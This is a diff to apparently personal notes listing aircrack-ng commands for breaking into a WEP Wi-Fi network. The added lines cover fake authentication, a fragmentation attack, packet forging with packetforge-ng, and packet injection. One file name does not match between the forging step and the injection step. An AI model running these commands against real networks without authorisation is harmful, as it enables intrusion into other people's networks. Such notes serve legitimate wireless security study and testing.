@@ -83,8 +83,12 @@ airmon-ng start wlan0 3
 
 airodump-ng -c 3 --bssid <mac-address> -w clearcap mon0 : captuure data packet
 
-aireplay-ng -1 0 -e <essid> -a <bssid> -h <my mac address> mon0 : fake authentication attack start with this
+aireplay-ng -1 60 -e <essid> -a <bssid> -h <my mac address> mon0 : fake authentication attack start with this
 
+aireplay-ng -5 -b <bssid> -h <my mac address> mon0 : fragmentation attack 
 
+packetforge-ng -0 -a <bssid> -h <my mac address> -l 192.168.1.100 -k 192.168.1.255 -y fragment.xor -w injectme.cap : creating the packet
 
+tcpdump -n -vvv -e -s0 -r injectme.cap : check
 
+aireplay-ng -2 -r inject.cap mon0 : injecting data in the network
